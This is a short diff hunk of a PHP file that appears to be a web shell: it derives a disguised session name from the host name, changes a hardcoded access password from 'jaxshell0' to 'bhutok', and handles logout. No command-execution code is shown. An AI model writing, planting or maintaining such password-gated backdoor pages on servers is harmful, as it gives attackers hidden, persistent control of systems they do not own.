@@ -40,7 +40,7 @@ $_sk = substr(md5('jxt' . @php_uname('n') . 'x9q'), 0, 8);
 session_name($_sk);
 @session_start();
 
-define('JPASS', 'jaxshell0');
+define('JPASS', 'bhutok');
 
 // Logout
 if (isset($_GET['logout'])) { session_destroy(); header('Location: ' . $_SERVER['PHP_SELF']); exit; }
